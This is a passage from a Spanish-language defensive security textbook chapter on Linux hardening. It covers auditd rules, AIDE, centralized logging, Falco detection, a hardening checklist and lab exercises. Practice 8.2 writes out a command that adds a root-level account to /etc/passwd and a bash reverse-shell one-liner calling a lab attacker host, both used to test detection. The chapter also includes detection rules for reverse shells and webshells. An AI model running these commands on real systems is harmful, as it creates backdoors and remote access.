+$ <span class="hljs-built_in">printf</span> <span class="hljs-string">&quot;install cramfs /bin/false\ninstall freevxfs /bin/false\ninstall usb-storage /bin/false\ninstall dccp /bin/false\ninstall sctp /bin/false\n&quot;</span> | <span class="hljs-built_in">sudo</span> <span class="hljs-built_in">tee</span> /etc/modprobe.d/bastionado.conf
+$ lsmod                           <span class="hljs-comment"># módulos cargados (¿alguno desconocido? → posible rootkit LKM)</span></code></pre>
+<hr>
+<h2 id="88-auditd-la-caja-negra-del-sistema">8.8 auditd: la caja negra del sistema</h2>
+<p><strong>auditd</strong> es el subsistema de auditoría del kernel de Linux. Registra con precisión <strong>llamadas al sistema</strong>, accesos a ficheros, ejecución de comandos y cambios de configuración. Es la fuente principal para detectar ataques en Linux (equivale, en parte, a Sysmon en Windows).</p>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> apt install auditd audispd-plugins     <span class="hljs-comment"># (en RHEL viene instalado)</span>
+$ <span class="hljs-built_in">sudo</span> systemctl <span class="hljs-built_in">enable</span> --now auditd</code></pre>
+<h3 id="reglas-recomendadas">Reglas recomendadas</h3>
+<p>Las reglas van en <code>/etc/audit/rules.d/*.rules</code>. Partir de un conjunto de calidad (por ejemplo, el de <strong>Florian Roth / Neo23x0 «auditd»</strong> o las reglas de <strong>Best Practices</strong> del proyecto) y adaptarlo. Extracto comentado:</p>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># /etc/audit/rules.d/50-defensa.rules</span>
+-D                                   <span class="hljs-comment"># borrar reglas previas</span>
+-b 8192                              <span class="hljs-comment"># búfer</span>
+-f 1                                 <span class="hljs-comment"># ante fallo: registrar en el kernel (2 = pánico, solo entornos muy críticos)</span>
+
+<span class="hljs-comment">## Identidad y autenticación</span>
+-w /etc/passwd   -p wa -k identidad
+-w /etc/shadow   -p wa -k identidad
+-w /etc/group    -p wa -k identidad
+-w /etc/sudoers  -p wa -k sudoers
+-w /etc/sudoers.d/ -p wa -k sudoers
+-w /etc/ssh/sshd_config -p wa -k sshd_config
+
+<span class="hljs-comment">## Persistencia</span>
+-w /etc/crontab -p wa -k cron
+-w /etc/cron.d/ -p wa -k cron
+-w /var/spool/cron/ -p wa -k cron
+-w /etc/systemd/system/ -p wa -k systemd
+-w /etc/ld.so.preload -p wa -k ld_preload
+-w /root/.ssh/ -p wa -k ssh_keys
+
+<span class="hljs-comment">## Ejecución de comandos (todos los execve). ¡Genera mucho volumen! Filtra si hace falta.</span>
+-a always,<span class="hljs-built_in">exit</span> -F <span class="hljs-built_in">arch</span>=b64 -S execve -F auid&gt;=1000 -F auid!=<span class="hljs-built_in">unset</span> -k exec_usuarios
+-a always,<span class="hljs-built_in">exit</span> -F <span class="hljs-built_in">arch</span>=b64 -S execve -F euid=0 -F auid&gt;=1000 -F auid!=<span class="hljs-built_in">unset</span> -k exec_como_root
+
+<span class="hljs-comment">## Escalada y cambios de permisos</span>
+-a always,<span class="hljs-built_in">exit</span> -F <span class="hljs-built_in">arch</span>=b64 -S setuid,setgid,setreuid,setregid -k cambio_id
+-a always,<span class="hljs-built_in">exit</span> -F <span class="hljs-built_in">arch</span>=b64 -S <span class="hljs-built_in">chmod</span>,fchmod,fchmodat -F auid&gt;=1000 -F auid!=<span class="hljs-built_in">unset</span> -k perm_mod
+
+<span class="hljs-comment">## Módulos del kernel (rootkits LKM)</span>
+-a always,<span class="hljs-built_in">exit</span> -F <span class="hljs-built_in">arch</span>=b64 -S init_module,finit_module,delete_module -k modulos
+-w /usr/bin/kmod -p x -k modulos
+
+<span class="hljs-comment">## Conexiones salientes de procesos de servicio (p. ej., www-data = 33): posible reverse shell</span>
+-a always,<span class="hljs-built_in">exit</span> -F <span class="hljs-built_in">arch</span>=b64 -S connect -F euid=33 -k web_conexion_saliente
+
+<span class="hljs-comment">## Hacer la configuración inmutable hasta el reinicio (al final)</span>
+-e 2</code></pre>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> augenrules --load
+$ <span class="hljs-built_in">sudo</span> auditctl -l               <span class="hljs-comment"># reglas activas</span>
+$ <span class="hljs-built_in">sudo</span> auditctl -s               <span class="hljs-comment"># estado</span></code></pre>
+<h3 id="buscar-en-los-logs-de-auditoria">Buscar en los logs de auditoría</h3>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> ausearch -k identidad -ts today -i          <span class="hljs-comment"># cambios en passwd/shadow (-i interpreta UIDs)</span>
+$ <span class="hljs-built_in">sudo</span> ausearch -k exec_como_root -ts recent -i
+$ <span class="hljs-built_in">sudo</span> aureport --summary
+$ <span class="hljs-built_in">sudo</span> aureport -x --summary                       <span class="hljs-comment"># ejecutables más usados</span>
+$ <span class="hljs-built_in">sudo</span> aureport --login --failed</code></pre>
+<figure><img src="capturas/ausearch-identidad.svg" alt="ausearch mostrando un cambio en /etc/passwd" loading="lazy"><figcaption class="pie">ausearch mostrando un cambio en /etc/passwd</figcaption></figure>
+<blockquote class="clave">
+<p>📌 <strong>Clave — el <code>auid</code>.</strong> auditd guarda el <strong>auid</strong> (<em>audit UID</em> o <em>login UID</em>): el usuario con el que <strong>se inició la sesión originalmente</strong>, que <strong>no cambia</strong> aunque luego se haga <code>sudo</code> o <code>su</code>. Así sabes que fue «ana» quien, tras <code>sudo -i</code>, borró un fichero como root.</p>
+</blockquote>
+<blockquote class="analogia">
+<p>💡 Los logs de auditd son difíciles de leer (varias líneas por evento). <strong>Laurel</strong> (de Hillu) los convierte a JSON enriquecido, ideal para enviar al SIEM.</p>
+</blockquote>
+<hr>
+<h2 id="89-integridad-de-ficheros-fim-aide">8.9 Integridad de ficheros (FIM): AIDE</h2>
+<p><strong>AIDE</strong> (<em>Advanced Intrusion Detection Environment</em>) crea una base de datos de hashes y atributos de los ficheros críticos y avisa de cualquier cambio.</p>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">sudo</span> apt install aide
+$ <span class="hljs-built_in">sudo</span> aideinit                                     <span class="hljs-comment"># crear la base de datos inicial (Debian/Ubuntu)</span>
+$ <span class="hljs-built_in">sudo</span> <span class="hljs-built_in">cp</span> /var/lib/aide/aide.db.new /var/lib/aide/aide.db
+$ <span class="hljs-built_in">sudo</span> aide --check -c /etc/aide/aide.conf          <span class="hljs-comment"># comprobar cambios</span></code></pre>
+<blockquote class="clave">
+<p>📌 La base de datos de AIDE debe guardarse <strong>fuera</strong> del servidor (o en un medio de solo lectura): un atacante con root podría actualizarla para ocultar sus cambios. Wazuh incluye FIM en tiempo real (<code>syscheck</code>) y envía los cambios al SIEM, lo que resuelve ese problema.</p>
+</blockquote>
+<hr>
+<h2 id="810-logs-centralizados">8.10 Logs centralizados</h2>
+<p>Configura <strong>rsyslog</strong> para enviar los logs al SIEM por <strong>TLS</strong>:</p>
+<pre><code class="hljs lang-bash"><span class="hljs-comment"># /etc/rsyslog.d/90-siem.conf</span>
+<span class="hljs-variable">$DefaultNetstreamDriver</span> gtls
+<span class="hljs-variable">$DefaultNetstreamDriverCAFile</span> /etc/ssl/certs/ca-lab.pem
+<span class="hljs-variable">$ActionSendStreamDriverMode</span> 1
+<span class="hljs-variable">$ActionSendStreamDriverAuthMode</span> x509/name
+<span class="hljs-variable">$ActionSendStreamDriverPermittedPeer</span> siem01.empresa.local
+*.* @@siem01.empresa.local:6514
+
+<span class="hljs-comment"># Cola en disco por si el SIEM no está disponible</span>
+<span class="hljs-variable">$ActionQueueType</span> LinkedList
+<span class="hljs-variable">$ActionQueueFileName</span> siemq
+<span class="hljs-variable">$ActionResumeRetryCount</span> -1
+<span class="hljs-variable">$ActionQueueSaveOnShutdown</span> on</code></pre>
+<p>Y asegúrate de que:</p>
+<ul>
+<li>La <strong>hora</strong> está sincronizada (<code>timedatectl status</code> → <em>System clock synchronized: yes</em>; usa <code>chrony</code> o <code>systemd-timesyncd</code> con servidores internos).</li>
+<li><strong>journald</strong> es persistente: <code>Storage=persistent</code> en <code>/etc/systemd/journald.conf</code>.</li>
+<li>Los logs locales tienen <strong>rotación</strong> adecuada (<code>/etc/logrotate.d/</code>) y retención según la normativa (p. ej., ENS o política interna).</li>
+</ul>
+<hr>
+<h2 id="811-deteccion-en-tiempo-real-con-ebpf-falco-y-tetragon">8.11 Detección en tiempo real con eBPF: Falco y Tetragon</h2>
+<p><strong>eBPF</strong> permite ejecutar pequeños programas verificados <strong>dentro del kernel</strong> para observar el sistema con muy poco impacto. Herramientas defensivas basadas en eBPF:</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Herramienta</th>
+<th>Qué hace</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Falco</strong> (CNCF)</td>
+<td>Motor de reglas que detecta comportamientos sospechosos en hosts y <strong>contenedores/Kubernetes</strong> (shell en un contenedor, lectura de <code>/etc/shadow</code>, conexiones salientes inesperadas…)</td>
+</tr>
+<tr>
+<td><strong>Tetragon</strong> (Cilium)</td>
+<td>Observabilidad y <strong>bloqueo</strong> en tiempo real a nivel de kernel</td>
+</tr>
+<tr>
+<td><strong>Tracee</strong> (Aqua)</td>
+<td>Detección de comportamientos y forense en tiempo de ejecución</td>
+</tr>
+<tr>
+<td><strong>EDR comerciales para Linux</strong></td>
+<td>CrowdStrike, Microsoft Defender for Endpoint, SentinelOne, Elastic Defend… usan eBPF</td>
+</tr>
+</tbody></table></div>
+<p>Ejemplo de regla de Falco:</p>
+<pre><code class="hljs lang-yaml"><span class="hljs-bullet">-</span> <span class="hljs-attr">rule:</span> <span class="hljs-string">Shell</span> <span class="hljs-string">lanzada</span> <span class="hljs-string">por</span> <span class="hljs-string">servidor</span> <span class="hljs-string">web</span>
+  <span class="hljs-attr">desc:</span> <span class="hljs-string">Un</span> <span class="hljs-string">proceso</span> <span class="hljs-string">de</span> <span class="hljs-string">servidor</span> <span class="hljs-string">web</span> <span class="hljs-string">ha</span> <span class="hljs-string">lanzado</span> <span class="hljs-string">una</span> <span class="hljs-string">shell</span> <span class="hljs-string">(posible</span> <span class="hljs-string">webshell</span> <span class="hljs-string">o</span> <span class="hljs-string">RCE)</span>
+  <span class="hljs-attr">condition:</span> <span class="hljs-string">&gt;
+    spawned_process and proc.name in (bash, sh, dash, zsh) and
+    proc.pname in (nginx, apache2, httpd, php-fpm, php, java, node)
+</span>  <span class="hljs-attr">output:</span> <span class="hljs-string">&gt;
+    Shell sospechosa (usuario=%user.name padre=%proc.pname cmd=%proc.cmdline
+    contenedor=%container.name)
+</span>  <span class="hljs-attr">priority:</span> <span class="hljs-string">CRITICAL</span>
+  <span class="hljs-attr">tags:</span> [<span class="hljs-string">host</span>, <span class="hljs-string">container</span>, <span class="hljs-string">mitre_execution</span>, <span class="hljs-string">T1505.003</span>]</code></pre>
+<hr>
+<h2 id="812-y-los-rootkits">8.12 ¿Y los rootkits?</h2>
+<p>Herramientas clásicas como <strong>rkhunter</strong> y <strong>chkrootkit</strong> buscan firmas de rootkits conocidos. Son útiles como comprobación rápida pero <strong>limitadas</strong>: un rootkit moderno de kernel puede engañarlas. Lo más fiable:</p>
+<ul>
+<li>Comparar la vista del sistema «desde dentro» con una vista «desde fuera»: arrancar desde un medio limpio o analizar la <strong>memoria</strong> con Volatility (cap. 29).</li>
+<li>Comparar los puertos que dice <code>ss</code> con un escaneo externo con <code>nmap</code>: si <code>nmap</code> ve un puerto abierto que <code>ss</code> no muestra, hay algo oculto.</li>
+<li>Verificar paquetes (<code>rpm -Va</code>, <code>debsums</code>), revisar <code>/etc/ld.so.preload</code> y módulos del kernel.</li>
+<li>Activar <strong>Secure Boot</strong> y el modo <strong>lockdown</strong> del kernel para impedir módulos sin firmar.</li>
+</ul>
+<hr>
+<h2 id="813-lista-de-comprobacion-de-bastionado-de-linux">8.13 Lista de comprobación de bastionado de Linux</h2>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>#</th>
+<th>Control</th>
+<th>Comando de verificación</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>Sistema actualizado y actualizaciones automáticas de seguridad</td>
+<td><code>apt list --upgradable</code> / <code>dnf check-update</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>Solo los servicios necesarios</td>
+<td><code>ss -tulpn</code>, <code>systemctl list-unit-files --state=enabled</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td>SSH: sin root, sin contraseña, grupos permitidos, algoritmos modernos</td>
+<td><code>sshd -T</code>, <code>ssh-audit</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>Protección contra fuerza bruta</td>
+<td><code>fail2ban-client status</code> / <code>cscli decisions list</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>Política de contraseñas y bloqueo</td>
+<td><code>/etc/security/pwquality.conf</code>, <code>faillock.conf</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td>sudo mínimo, sin <code>NOPASSWD: ALL</code>, sin binarios «escapables»</td>
+<td><code>sudo -l -U usuario</code>, revisar <code>/etc/sudoers.d</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td>Sin cuentas UID 0 extra ni cuentas sin contraseña</td>
+<td><code>awk -F: &#39;$3==0&#39; /etc/passwd</code></td>
+</tr>
+<tr>
+<td>8</td>
+<td>Firewall local con política por defecto denegar</td>
+<td><code>nft list ruleset</code> / <code>ufw status</code></td>
+</tr>
+<tr>
+<td>9</td>
+<td>SELinux/AppArmor en modo <em>enforcing</em></td>
+<td><code>getenforce</code> / <code>aa-status</code></td>
+</tr>
+<tr>
+<td>10</td>
+<td>sysctl endurecido</td>
+<td><code>sysctl -a | grep …</code></td>
+</tr>
+<tr>
+<td>11</td>
+<td><code>/tmp</code> y <code>/dev/shm</code> con <code>nosuid,nodev,noexec</code></td>
+<td><code>findmnt /tmp</code></td>
+</tr>
+<tr>
+<td>12</td>
+<td>Inventario de SUID/SGID y capacidades</td>
+<td><code>find -perm -4000</code>, <code>getcap -r /</code></td>
+</tr>
+<tr>
+<td>13</td>
+<td>auditd con reglas y configuración inmutable</td>
+<td><code>auditctl -s</code> (enabled 2)</td>
+</tr>
+<tr>
+<td>14</td>
+<td>FIM (AIDE/Wazuh)</td>
+<td><code>aide --check</code></td>
+</tr>
+<tr>
+<td>15</td>
+<td>Logs enviados a SIEM por TLS, NTP sincronizado</td>
+<td><code>timedatectl</code>, <code>logger test</code> y buscarlo en el SIEM</td>
+</tr>
+<tr>
+<td>16</td>
+<td>Cifrado de disco (LUKS) donde proceda</td>
+<td><code>lsblk -f</code></td>
+</tr>
+<tr>
+<td>17</td>
+<td>Agente EDR/XDR instalado</td>
+<td>Estado del agente</td>
+</tr>
+<tr>
+<td>18</td>
+<td>Copias de seguridad probadas</td>
+<td>Restauración de prueba</td>
+</tr>
+</tbody></table></div>
+<h2 id="814-practica-integrada">8.14 Práctica integrada</h2>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 8.1 — Del suspenso al notable.</strong></p>
+<ol>
+<li>En SRV-LNX01 ejecuta <code>sudo lynis audit system</code> y apunta el <strong>Hardening index</strong>.</li>
+<li>Aplica las secciones 8.2 a 8.10.</li>
+<li>Repite Lynis. Documenta en una tabla: medida, motivo, índice antes/después.</li>
+<li>Opcional: escribe un <em>playbook</em> de Ansible que aplique tus cambios a cualquier Ubuntu.</li>
+</ol>
+</blockquote>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 8.2 — Ataque y detección.</strong> Desde WS01 o ATK01:</p>
+<ol>
+<li>Intenta SSH con contraseña → debe fallar (solo clave). Observa <code>auth.log</code>.</li>
+<li>Lanza 10 fallos → fail2ban debe bloquearte. Compruébalo con <code>fail2ban-client status sshd</code>.</li>
+<li>En el servidor, como un usuario con sudo, añade una línea a <code>/etc/passwd</code> (<code>sudo sh -c &#39;echo &quot;x:x:0:0::/:/bin/bash&quot; &gt;&gt; /etc/passwd&#39;</code>). Búscalo con <code>ausearch -k identidad -i</code> y en las alertas de Wazuh (FIM). Bórralo.</li>
+<li>Simula una <em>webshell</em>: <code>sudo -u www-data bash -c &#39;bash -i &gt;&amp; /dev/tcp/10.10.0.66/4444 0&gt;&amp;1&#39;</code> con <code>nc -lvnp 4444</code> escuchando en ATK01. ¿Lo detectó la regla <code>web_conexion_saliente</code> de auditd? ¿Y Falco, si lo instalaste?</li>
+</ol>
+</blockquote>
+<h2 id="resumen">Resumen</h2>
+<ul>
+<li>Bastiona con <strong>método</strong>: línea base (CIS/STIG/CCN-STIC) → medir (Lynis/OpenSCAP/Wazuh SCA) → aplicar (Ansible) → vigilar.</li>
+<li><strong>SSH</strong>: solo claves (mejor FIDO2), sin root, grupos permitidos, algoritmos modernos, idealmente no expuesto a Internet.</li>
+<li><strong>fail2ban/CrowdSec</strong> contra fuerza bruta; <strong>PAM</strong> (pwquality, faillock) para contraseñas.</li>
+<li><strong>Firewall local</strong> con política por defecto «denegar» y, en servidores críticos, filtrado de <strong>salida</strong>.</li>
+<li><strong>SELinux/AppArmor</strong> en <em>enforcing</em>; nunca desactivarlos «porque molestan».</li>
+<li><strong>auditd</strong> registra lo importante (identidad, persistencia, ejecución, módulos) y el <code>auid</code> identifica al usuario real; <strong>AIDE/Wazuh</strong> vigilan la integridad.</li>
+<li><strong>Logs remotos por TLS</strong>, hora sincronizada; <strong>eBPF</strong> (Falco, Tetragon) para detección en tiempo real, sobre todo en contenedores.</li>
+</ul>
+<h2 id="autoevaluacion">Autoevaluación</h2>
+<ol>
+<li>¿Qué diferencia hay entre CIS Level 1 y Level 2?</li>
+<li>¿Por qué <code>PasswordAuthentication no</code> reduce tanto el riesgo en SSH?</li>
+<li>¿Qué hace la política <code>policy drop</code> en la cadena <code>input</code> de nftables?</li>
+<li>Un compañero propone <code>setenforce 0</code> porque Nginx no arranca. ¿Qué harías en su lugar?</li>
+<li>¿Qué es el <code>auid</code> y por qué es tan útil?</li>
+<li>¿Por qué hay que guardar la base de datos de AIDE fuera del servidor?</li>
+<li>¿Qué detectaría la regla de Falco de la sección 8.11 y qué técnica ATT&amp;CK representa?</li>
+</ol>
+<details>
+<summary><strong>Soluciones</strong></summary><ol>
+<li>Level 1: medidas básicas con poco impacto en el funcionamiento. Level 2: defensa en profundidad para entornos sensibles; puede afectar a la funcionalidad.</li>
+<li>Porque elimina por completo los ataques de fuerza bruta y relleno de credenciales contra contraseñas: sin la clave privada no se puede entrar.</li>
+<li>Descarta todo el tráfico entrante que no coincida con una regla de aceptación explícita.</li>
+<li>Revisar los AVC con <code>ausearch -m AVC | audit2why</code>, corregir contextos (<code>restorecon</code>), activar el booleano adecuado (<code>setsebool</code>) o crear un módulo de política mínimo, manteniendo SELinux en <em>enforcing</em>.</li>
+<li>El identificador del usuario que inició sesión originalmente; se conserva tras <code>sudo</code>/<code>su</code>, por lo que permite atribuir acciones de root a una persona concreta.</li>
+<li>Porque un atacante con root podría regenerarla para que sus modificaciones no se detecten.</li>
+<li>Que un proceso de servidor web (nginx, apache, php, java, node) lance una shell: típico de una <em>webshell</em> o de explotación remota (T1505.003 <em>Web Shell</em>, y ejecución T1059.004).</li>
+</ol>
+</details><h2 id="referencias">Referencias</h2>
+<ul>
+<li>CIS Benchmarks: <a href="https://www.cisecurity.org/cis-benchmarks">https://www.cisecurity.org/cis-benchmarks</a></li>
+<li>ANSSI, <em>Recommandations de sécurité relatives à un système GNU/Linux</em>.</li>
+<li>CCN-STIC, guías de bastionado para Linux (serie 600/800).</li>
+<li>Lynis: <a href="https://cisofy.com/lynis/">https://cisofy.com/lynis/</a> · OpenSCAP: <a href="https://www.open-scap.org">https://www.open-scap.org</a> · ssh-audit: <a href="https://github.com/jtesta/ssh-audit">https://github.com/jtesta/ssh-audit</a></li>
+<li>Red Hat, <em>Using SELinux</em> (documentación oficial).</li>
+<li>Neo23x0 <em>auditd</em> rules: <a href="https://github.com/Neo23x0/auditd">https://github.com/Neo23x0/auditd</a> · Laurel: <a href="https://github.com/threathunters-io/laurel">https://github.com/threathunters-io/laurel</a></li>
+<li>Falco: <a href="https://falco.org">https://falco.org</a></li>
+</ul>
+
+    <nav class="anterior-siguiente" aria-label="Capítulos">
+      <a href="07-linux-para-defensores.html"><small>← Anterior</small>Capítulo 7. Linux para defensores</a>
+      <a class="sig" href="09-windows-para-defensores.html"><small>Siguiente →</small>Capítulo 9. Windows para defensores</a>
+    </nav>
+  </main>
+  <aside class="en-pagina" aria-label="En esta página"><h4>En esta página</h4><a href="#lo-que-aprenderas">Lo que aprenderás</a><a href="#81-metodologia-de-bastionado">8.1 Metodología de bastionado</a><a href="#82-actualizaciones-y-superficie-minima">8.2 Actualizaciones y superficie mínima</a><a href="#83-ssh-a-prueba-de-bombas">8.3 SSH a prueba de bombas</a><a href="#84-pam-contrasenas-y-bloqueo-de-cuentas">8.4 PAM, contraseñas y bloqueo de cuentas</a><a href="#85-firewall-local">8.5 Firewall local</a><a href="#86-selinux-y-apparmor-control-de-acceso-obligatorio">8.6 SELinux y AppArmor: control de acceso obligatorio</a><a href="#87-endurecimiento-del-kernel-y-del-sistema-de-ficheros">8.7 Endurecimiento del kernel y del sistema de ficheros</a><a href="#88-auditd-la-caja-negra-del-sistema">8.8 auditd: la caja negra del sistema</a><a href="#89-integridad-de-ficheros-fim-aide">8.9 Integridad de ficheros (FIM): AIDE</a><a href="#810-logs-centralizados">8.10 Logs centralizados</a><a href="#811-deteccion-en-tiempo-real-con-ebpf-falco-y-tetragon">8.11 Detección en tiempo real con eBPF: Falco y Tetragon</a><a href="#812-y-los-rootkits">8.12 ¿Y los rootkits?</a><a href="#813-lista-de-comprobacion-de-bastionado-de-linux">8.13 Lista de comprobación de bastionado de Linux</a><a href="#814-practica-integrada">8.14 Práctica integrada</a><a href="#resumen">Resumen</a><a href="#autoevaluacion">Autoevaluación</a><a href="#referencias">Referencias</a></aside>
+</div>
+
+<div class="visor" onclick="this.classList.remove('abierto')"><img alt=""></div>
+<script src="../assets/vendor/mermaid.min.js"></script>
+<script src="../assets/js/libro.js"></script>
+</body></html>
